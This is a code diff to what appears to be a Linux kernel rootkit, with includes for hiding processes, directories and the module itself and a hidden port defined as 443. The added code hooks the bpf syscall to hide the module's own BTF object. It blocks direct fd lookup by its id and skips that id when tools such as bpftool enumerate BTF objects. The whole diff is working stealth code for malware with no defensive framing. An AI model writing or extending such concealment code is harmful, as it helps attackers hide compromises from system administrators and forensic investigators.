@@ -3,6 +3,7 @@
 #include "../include/hidden_pids.h"
 #include "../include/bpf_hook.h"
 #include "../include/hiding_directory_def.h"
+#include "../include/hide_module.h"
 
 #ifndef HIDDEN_PORT
 #define HIDDEN_PORT     443
@@ -932,7 +933,41 @@ static asmlinkage long (*orig_bpf_ia32)(const struct pt_regs *);
 
 static notrace asmlinkage long hook_bpf(const struct pt_regs *regs)
 {
+    int cmd;
+    union bpf_attr __user *uattr;
+    u32 id, hidden;
+    long rc;
+
     if (!orig_bpf) return -ENOSYS;
+
+    /* v8.9 (F7): filter BTF enumeration commands so bpftool btf list
+     * does not expose our module's BTF object via the idr walk. */
+    hidden = READ_ONCE(nch_hidden_btf_id);
+    if (hidden) {
+        cmd   = (int)regs->di;
+        uattr = (union bpf_attr __user *)(unsigned long)regs->si;
+
+        /* BPF_BTF_GET_FD_BY_ID: block direct fd lookup for hidden id */
+        if (cmd == BPF_BTF_GET_FD_BY_ID && uattr) {
+            if (!get_user(id, &uattr->btf_id) && id == hidden)
+                return -ENOENT;
+        }
+
+        /* BPF_BTF_GET_NEXT_ID: skip over hidden id in the idr walk.
+         * Let orig run; if it hands back our id, forward start_id
+         * past it and re-invoke so userspace never sees the entry. */
+        if (cmd == BPF_BTF_GET_NEXT_ID && uattr) {
+            rc = orig_bpf(regs);
+            if (rc == 0 && !get_user(id, &uattr->next_id) &&
+                id == hidden) {
+                /* Advance start_id beyond the hidden entry */
+                if (!put_user(id, &uattr->start_id))
+                    rc = orig_bpf(regs);
+            }
+            return rc;
+        }
+    }
+
     return orig_bpf(regs);
 }
 
